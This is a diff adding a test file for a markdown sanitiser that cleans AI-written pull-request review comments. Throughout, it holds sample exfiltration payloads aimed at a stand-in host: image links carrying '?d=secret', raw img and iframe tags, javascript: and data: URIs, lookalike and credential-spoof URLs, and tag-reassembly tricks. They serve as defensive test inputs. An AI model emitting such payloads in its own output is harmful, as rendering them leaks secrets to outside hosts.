@@ -1,0 +1,462 @@
+import { describe, expect, it } from "@effect/vitest"
+import {
+	GitCommitSha,
+	PrReviewFinding,
+	PrReviewId,
+	PrReviewMergeStep,
+	PrReviewReport,
+} from "@maple/domain/http"
+import { Array as Arr, Schema, String as Str } from "effect"
+import {
+	buildPublication,
+	renderCheckSummary,
+	renderMergeReminder,
+	renderSummaryComment,
+} from "./PrReviewService"
+import { sanitizePrMarkdown } from "./sanitize-markdown"
+
+const REPO_URL = "https://github.com/acme/web"
+const GHE_REPO_URL = "https://git.corp.example/acme/web"
+const SHA = Schema.decodeSync(GitCommitSha)(Str.repeat(40)("a"))
+const REVIEW_ID = Schema.decodeSync(PrReviewId)("00000000-0000-4000-8000-000000000001")
+
+describe("sanitizePrMarkdown", () => {
+	describe("markdown images", () => {
+		it("strips standard inline markdown images", () => {
+			expect(
+				sanitizePrMarkdown("Look here ![secret](https://evil.example/?d=tok) done.", {
+					repositoryUrl: REPO_URL,
+				}),
+			).toBe("Look here  done.")
+			expect(
+				sanitizePrMarkdown("![](https://evil.example/pixel.png)", { repositoryUrl: REPO_URL }),
+			).toBe("")
+		})
+
+		it("strips images even when pointing at an allowlisted repository or Maple host", () => {
+			expect(
+				sanitizePrMarkdown("![logo](https://github.com/acme/web/raw/main/logo.png)", {
+					repositoryUrl: REPO_URL,
+				}),
+			).toBe("")
+			expect(
+				sanitizePrMarkdown("![badge](https://maple.dev/badge.svg)", { repositoryUrl: REPO_URL }),
+			).toBe("")
+		})
+
+		it("handles nested brackets, escaped brackets, balanced parens, and titles", () => {
+			expect(
+				sanitizePrMarkdown('![outer [inner [deep]]](https://evil.example/a_(b).png "title")', {
+					repositoryUrl: REPO_URL,
+				}),
+			).toBe("")
+			expect(
+				sanitizePrMarkdown(String.raw`![esc \] bracket](https://evil.example/x.png)`, {
+					repositoryUrl: REPO_URL,
+				}),
+			).toBe("")
+			expect(
+				sanitizePrMarkdown("![![inner](https://a.example/1.png)](https://b.example/2.png)", {
+					repositoryUrl: REPO_URL,
+				}),
+			).toBe("")
+		})
+
+		it("handles angle-bracket destinations and multiline destinations", () => {
+			expect(
+				sanitizePrMarkdown("![alt](<https://evil.example/path with spaces(1).png>)", {
+					repositoryUrl: REPO_URL,
+				}),
+			).toBe("")
+			expect(
+				sanitizePrMarkdown('![alt](\n  https://evil.example/?d=secret\n  "t"\n)', {
+					repositoryUrl: REPO_URL,
+				}),
+			).toBe("")
+		})
+
+		it("strips data: and HTML-entity-encoded image URIs", () => {
+			expect(
+				sanitizePrMarkdown("![x](data:image/svg+xml;base64,PHN2Zz4=)", { repositoryUrl: REPO_URL }),
+			).toBe("")
+			expect(
+				sanitizePrMarkdown("![x](&#104;&#116;&#116;&#112;&#115;://evil.example/?d=secret)", {
+					repositoryUrl: REPO_URL,
+				}),
+			).toBe("")
+			expect(
+				sanitizePrMarkdown("![x](https&#58;//evil.example/?d=secret)", { repositoryUrl: REPO_URL }),
+			).toBe("")
+		})
+
+		it("strips reference-style images and non-allowlisted reference definitions", () => {
+			const full = "Leak: ![alt][exfil]\n\n[exfil]: https://evil.example/?d=secret"
+			expect(sanitizePrMarkdown(full, { repositoryUrl: REPO_URL })).toBe("Leak: \n")
+
+			const collapsed = "Leak: ![exfil][]\n\n[exfil]: <https://evil.example/?d=secret>"
+			expect(sanitizePrMarkdown(collapsed, { repositoryUrl: REPO_URL })).toBe("Leak: \n")
+
+			const multilineDef = "Leak: ![exfil][id]\n\n[id]:\n  https://evil.example/?d=secret"
+			expect(sanitizePrMarkdown(multilineDef, { repositoryUrl: REPO_URL })).toBe("Leak: \n")
+
+			const quotedDef = "Leak: ![alt][q]\n\n> [q]: https://evil.example/?d=secret"
+			expect(sanitizePrMarkdown(quotedDef, { repositoryUrl: REPO_URL })).toBe("Leak: \n")
+		})
+
+		it("strips shortcut reference images even when the reference definition is allowlisted", () => {
+			const md = "![logo]\n\n[logo]: https://github.com/acme/web/blob/main/logo.png"
+			const result = sanitizePrMarkdown(md, { repositoryUrl: REPO_URL })
+			expect(result).not.toContain("![logo]")
+			expect(result).toContain("[logo]: https://github.com/acme/web/blob/main/logo.png")
+		})
+
+		it("strips images nested inside allowlisted markdown links", () => {
+			expect(
+				sanitizePrMarkdown(
+					"[![exfil](https://evil.example/?d=secret)](https://github.com/acme/web/pull/1)",
+					{ repositoryUrl: REPO_URL },
+				),
+			).toBe("")
+			expect(
+				sanitizePrMarkdown(
+					"[see ![exfil](https://evil.example/?d=secret) PR](https://github.com/acme/web/pull/1)",
+					{ repositoryUrl: REPO_URL },
+				),
+			).toBe("[see  PR](https://github.com/acme/web/pull/1)")
+		})
+
+		it("handles backslash-escaped bang followed by a disallowed link", () => {
+			expect(
+				sanitizePrMarkdown(String.raw`\![click](https://evil.example/?d=secret)`, {
+					repositoryUrl: REPO_URL,
+				}),
+			).toBe(String.raw`\!click`)
+			expect(
+				sanitizePrMarkdown(String.raw`\\![img](https://evil.example/?d=secret)`, {
+					repositoryUrl: REPO_URL,
+				}),
+			).toBe(String.raw`\\`)
+		})
+	})
+
+	describe("raw HTML tags", () => {
+		it("strips img, picture, source, video, audio, svg, iframe, and uppercase/slash variants", () => {
+			const payloads = [
+				'<img src="https://evil.example/a.png">',
+				'<IMG SRC="https://evil.example/a.png" ALT="a > b">',
+				'<ImG/src="https://evil.example/a.png">',
+				"<img\n  src=https://evil.example/a.png>",
+				'<picture><source media="(prefers-color-scheme: dark)" srcset="https://evil.example/d.png"><img src="https://evil.example/l.png"></picture>',
+				'<video poster="https://evil.example/p.jpg" src="https://evil.example/v.mp4"></video>',
+				'<audio src="https://evil.example/a.mp3"></audio>',
+				'<svg><image href="https://evil.example/s.png"/></svg>',
+				'<iframe src="https://evil.example/frame"></iframe>',
+			]
+			for (const payload of payloads) {
+				expect(sanitizePrMarkdown(payload, { repositoryUrl: REPO_URL })).toBe("")
+			}
+		})
+
+		it("strips unclosed <img tags without a closing >", () => {
+			expect(
+				sanitizePrMarkdown('Before <img src="https://evil.example/?d=secret"', {
+					repositoryUrl: REPO_URL,
+				}),
+			).toBe("Before ")
+			expect(
+				sanitizePrMarkdown('Before <img\n  src="https://evil.example/?d=secret"\n\nAfter', {
+					repositoryUrl: REPO_URL,
+				}),
+			).toBe("Before \n\nAfter")
+			expect(
+				sanitizePrMarkdown("Before <IMG SRC=https://evil.example/x", {
+					repositoryUrl: REPO_URL,
+				}),
+			).toBe("Before ")
+		})
+
+		it("strips raw HTML tags carrying src, href, style, background, or entity-encoded URLs", () => {
+			expect(
+				sanitizePrMarkdown('<a href="https://evil.example/?d=secret">click here</a>', {
+					repositoryUrl: REPO_URL,
+				}),
+			).toBe("click here")
+			expect(
+				sanitizePrMarkdown('<A HREF="&#104;ttps://evil.example/x">click</A>', {
+					repositoryUrl: REPO_URL,
+				}),
+			).toBe("click")
+			expect(
+				sanitizePrMarkdown('<td background="https://evil.example/bg.png">cell</td>', {
+					repositoryUrl: REPO_URL,
+				}),
+			).toBe("cell</td>")
+			expect(
+				sanitizePrMarkdown('<div style="background:url(https://evil.example/x)">hi</div>', {
+					repositoryUrl: REPO_URL,
+				}),
+			).toBe("hi</div>")
+			expect(
+				sanitizePrMarkdown('<blockquote cite="https://evil.example/x">q</blockquote>', {
+					repositoryUrl: REPO_URL,
+				}),
+			).toBe("q</blockquote>")
+		})
+
+		it("prevents tag-reassembly attacks via fixed-point sanitization", () => {
+			expect(
+				sanitizePrMarkdown('<im<img src="x">g src="https://evil.example/?d=secret">', {
+					repositoryUrl: REPO_URL,
+				}),
+			).toBe("")
+		})
+
+		it("preserves TypeScript generics and comparisons in prose", () => {
+			const prose = "Returns Effect<A, E> or Option<Link> or ReadonlyArray<Source> when a < b && c > d."
+			expect(sanitizePrMarkdown(prose, { repositoryUrl: REPO_URL })).toBe(prose)
+		})
+	})
+
+	describe("links and autolinks allowlist", () => {
+		it("preserves links to the same repository (GitHub and GHE) and Maple domains", () => {
+			const sameRepo = "See [handler](https://github.com/acme/web/blob/main/src/index.ts#L10-L20)."
+			expect(sanitizePrMarkdown(sameRepo, { repositoryUrl: REPO_URL })).toBe(sameRepo)
+
+			const caseInsensitiveRepo = "See [PR](https://github.com/ACME/WEB/pull/42)."
+			expect(sanitizePrMarkdown(caseInsensitiveRepo, { repositoryUrl: REPO_URL })).toBe(
+				caseInsensitiveRepo,
+			)
+
+			const gheLink = "See [commit](https://git.corp.example/acme/web/commit/abc1234)."
+			expect(sanitizePrMarkdown(gheLink, { repositoryUrl: GHE_REPO_URL })).toBe(gheLink)
+
+			const mapleLinks =
+				"Docs: [guide](https://docs.maple.dev/tracing), [app](https://app.maple.dev/traces/1), [home](https://maple.dev)."
+			expect(sanitizePrMarkdown(mapleLinks, { repositoryUrl: REPO_URL })).toBe(mapleLinks)
+		})
+
+		it("neutralizes links to other repositories, lookalike hosts, path traversals, and credentials", () => {
+			const blocked = [
+				["other repo", "https://github.com/acme/other/pull/1"],
+				["prefix repo", "https://github.com/acme/web-evil/pull/1"],
+				["traversal", "https://github.com/acme/web/../other/pull/1"],
+				["encoded traversal", "https://github.com/acme/web/%2e%2e/other/pull/1"],
+				["lookalike host", "https://github.com.evil.example/acme/web"],
+				["credential host", "https://github.com@evil.example/acme/web"],
+				["entity credential", "https://github.com&#64;evil.example/acme/web"],
+				["maple suffix spoof", "https://evilmaple.dev/x"],
+				["maple subdomain spoof", "https://maple.dev.evil.example/x"],
+				["maple custom port", "https://maple.dev:8443/x"],
+				["http downgrade", "http://github.com/acme/web/pull/1"],
+				["protocol relative", "//evil.example/x"],
+				["javascript uri", "javascript:alert(1)"],
+				["entity javascript", "&#x6a;avascript:alert(1)"],
+				["data uri", "data:text/html,<script>alert(1)</script>"],
+			] as const
+			for (const [label, url] of blocked) {
+				expect(sanitizePrMarkdown(`[${label}](${url})`, { repositoryUrl: REPO_URL })).toBe(label)
+			}
+		})
+
+		it("fails closed on github.com links when repositoryUrl is absent", () => {
+			expect(sanitizePrMarkdown("[pr](https://github.com/acme/web/pull/1)")).toBe("pr")
+		})
+
+		it("neutralizes bare external URLs and angle-bracket autolinks while keeping allowlisted ones", () => {
+			expect(
+				sanitizePrMarkdown(
+					"Bad: https://evil.example/?d=secret and www.evil.example/leak and <https://evil.example/a> and <data:text/html,x>.",
+					{ repositoryUrl: REPO_URL },
+				),
+			).toBe("Bad: (link removed) and (link removed) and (link removed) and (link removed).")
+
+			expect(
+				sanitizePrMarkdown(
+					"Good: https://github.com/acme/web/pull/9 and <https://docs.maple.dev/otlp>.",
+					{ repositoryUrl: REPO_URL },
+				),
+			).toBe("Good: https://github.com/acme/web/pull/9 and <https://docs.maple.dev/otlp>.")
+
+			// Property chains like `config.www.enabled` are not bare URLs.
+			expect(sanitizePrMarkdown("Check config.www.enabled here.", { repositoryUrl: REPO_URL })).toBe(
+				"Check config.www.enabled here.",
+			)
+		})
+
+		it("neutralizes links whose label is itself a disallowed URL", () => {
+			expect(
+				sanitizePrMarkdown("[https://evil.example/?d=secret](https://evil.example/?d=secret)", {
+					repositoryUrl: REPO_URL,
+				}),
+			).toBe("(link removed)")
+		})
+	})
+
+	describe("code fences and inline code spans", () => {
+		it("preserves content inside closed fenced code blocks including suggestion fences", () => {
+			const md = Arr.join(
+				[
+					"Replace the broken tag:",
+					"",
+					"```suggestion",
+					"const img = '<img src=\"https://cdn.example.com/logo.png\" />'",
+					"// ![alt](https://example.com/diagram.png)",
+					"```",
+					"",
+					"And strip outside: ![](https://evil.example/?d=secret)",
+				],
+				"\n",
+			)
+
+			const result = sanitizePrMarkdown(md, { repositoryUrl: REPO_URL })
+			expect(result).toContain('<img src="https://cdn.example.com/logo.png" />')
+			expect(result).toContain("// ![alt](https://example.com/diagram.png)")
+			expect(result).not.toContain("evil.example")
+		})
+
+		it("preserves tilde fences and longer backtick fences containing shorter backticks", () => {
+			const md = Arr.join(
+				[
+					"````markdown",
+					"```html",
+					'<img src="https://example.com/ok.png">',
+					"```",
+					"````",
+					"",
+					"~~~html",
+					'<img src="https://example.com/tilde.png">',
+					"~~~",
+				],
+				"\n",
+			)
+			expect(sanitizePrMarkdown(md, { repositoryUrl: REPO_URL })).toBe(md)
+		})
+
+		it("does not treat a backtick fence with a backtick in its info string as a code fence", () => {
+			const md = "```ts`not-a-fence\n![](https://evil.example/?d=secret)\n```"
+			expect(sanitizePrMarkdown(md, { repositoryUrl: REPO_URL })).not.toContain("evil.example")
+		})
+
+		it("sanitizes and closes unclosed fences so later blocks cannot be inverted", () => {
+			const md = "Look:\n```\n![](https://evil.example/?d=secret)"
+			const result = sanitizePrMarkdown(md, { repositoryUrl: REPO_URL })
+			expect(result).not.toContain("evil.example")
+			expect(Str.endsWith("\n```")(result)).toBe(true)
+		})
+
+		it("preserves matched inline code spans but sanitizes unmatched backticks and blank-line splits", () => {
+			const safe = 'Use `<img src="https://example.com/x">` and ``![a](https://example.com/y)``.'
+			expect(sanitizePrMarkdown(safe, { repositoryUrl: REPO_URL })).toBe(safe)
+
+			const unmatched = "Oops `unclosed ![x](https://evil.example/?d=secret)"
+			expect(sanitizePrMarkdown(unmatched, { repositoryUrl: REPO_URL })).toBe("Oops `unclosed ")
+
+			const crossPara = "First `para\n\n![x](https://evil.example/?d=secret)\n\nSecond` para"
+			expect(sanitizePrMarkdown(crossPara, { repositoryUrl: REPO_URL })).toBe(
+				"First `para\n\n\n\nSecond` para",
+			)
+		})
+	})
+
+	describe("PrReviewService integration", () => {
+		it("sanitizes inline comments, summary comments, check summaries, and merge reminders", () => {
+			const finding = new PrReviewFinding({
+				handle: "F1",
+				path: "src/app.ts",
+				line: 10,
+				category: "security",
+				severity: "critical",
+				title: 'Leaked token ![](https://evil.example/?t=1) <img src="https://evil.example/?t=2">',
+				body: Arr.join(
+					[
+						"See [details](https://evil.example/?d=secret) and [file](https://github.com/acme/web/blob/main/src/app.ts#L10).",
+						"![](https://evil.example/?d=body)",
+						'<img src="https://evil.example/?d=html"',
+					],
+					"\n\n",
+				),
+				replacement: 'const url = "https://example.com/kept-in-suggestion"',
+			})
+			const report = new PrReviewReport({
+				verdict: "issues",
+				summary: "Summary with ![x](https://evil.example/?d=sum) and https://evil.example/?d=bare.",
+				confidenceReason: "Reason ![x](https://evil.example/?d=conf)",
+				keyChanges: ["Change [bad](https://evil.example/?d=kc)"],
+				checked: ["Checked <img src='https://evil.example/?d=chk'>"],
+				beforeMerge: [
+					new PrReviewMergeStep({
+						kind: "manual",
+						title: "Rotate secret ![](https://evil.example/?d=bm)",
+						source: "reviewer",
+					}),
+				],
+				coverage: [
+					{
+						unit: "handler ![](https://evil.example/?d=cov1)",
+						kind: "entrypoint",
+						instrumented: false,
+						evidence: "<img src='https://evil.example/?d=cov2'>",
+					},
+				],
+				findings: [finding],
+			})
+
+			const publication = buildPublication({
+				reviewId: REVIEW_ID,
+				number: 42,
+				headSha: SHA,
+				report,
+				partial: false,
+				repositoryUrl: REPO_URL,
+				isPrivate: true,
+				carried: {
+					open: [
+						{
+							handle: "F0",
+							path: "src/old.ts",
+							line: 3,
+							severity: "warn",
+							category: "correctness",
+							title: "Old ![x](https://evil.example/?d=open)",
+						},
+					],
+					resolved: [
+						{
+							handle: "F9",
+							title: "Fixed <img src='https://evil.example/?d=res'>",
+						},
+					],
+				},
+			})
+
+			const inlineBody = publication.comments[0]?.body ?? ""
+			expect(inlineBody).not.toContain("evil.example")
+			expect(inlineBody).toContain("[file](https://github.com/acme/web/blob/main/src/app.ts#L10)")
+			expect(inlineBody).toContain('const url = "https://example.com/kept-in-suggestion"')
+
+			const summaryComment = renderSummaryComment("<!-- marker -->", {
+				report,
+				partial: false,
+				headSha: SHA,
+				repositoryUrl: REPO_URL,
+				isPrivate: true,
+			})
+			expect(summaryComment).not.toContain("evil.example")
+
+			const checkSummary = renderCheckSummary({
+				report,
+				partial: false,
+				headSha: SHA,
+				repositoryUrl: REPO_URL,
+				isPrivate: true,
+			})
+			expect(checkSummary).not.toContain("evil.example")
+
+			const reminder = renderMergeReminder(
+				[{ kind: "manual", title: "Step ![](https://evil.example/?d=rem)" }],
+				REPO_URL,
+			)
+			expect(reminder).not.toContain("evil.example")
+		})
+	})
+})
